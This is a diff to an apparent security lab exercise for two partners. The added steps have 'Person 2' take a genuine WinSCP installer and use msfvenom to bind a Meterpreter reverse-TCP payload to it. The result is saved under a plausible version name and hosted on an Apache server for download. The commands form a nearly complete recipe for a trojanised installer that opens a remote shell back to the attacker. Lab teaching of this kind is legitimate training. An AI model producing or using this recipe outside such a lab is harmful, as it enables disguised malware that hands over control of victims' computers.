@@ -10,3 +10,19 @@ make a note of Person 2's IP address.
 
 Person 2, download the original version of WinSCP to your Kali workstation:  [https://tinyurl.com/2nvuxe7m ](https://tinyurl.com/2nvuxe7m )
 
+**Steps**:
+
+Person 2: cd ~/Downloads & then type ls
+(check to see if WinSCP is there)
+
+Person 2: msfvenom  -x  WinSCP.exe  -p  windows/meterpreter/reverse_tcp  LHOST=X.X.X.X LPORT=8080  -f  exe  -o  WinSCP-3.8.5.exe
+
+Person 2: sudo cp WinSCP-3.8.5.exe /var/www/html
+
+Person 2: sudo service apache2 start
+
+Person 2: sudo service apache2 status
+
+
+
+
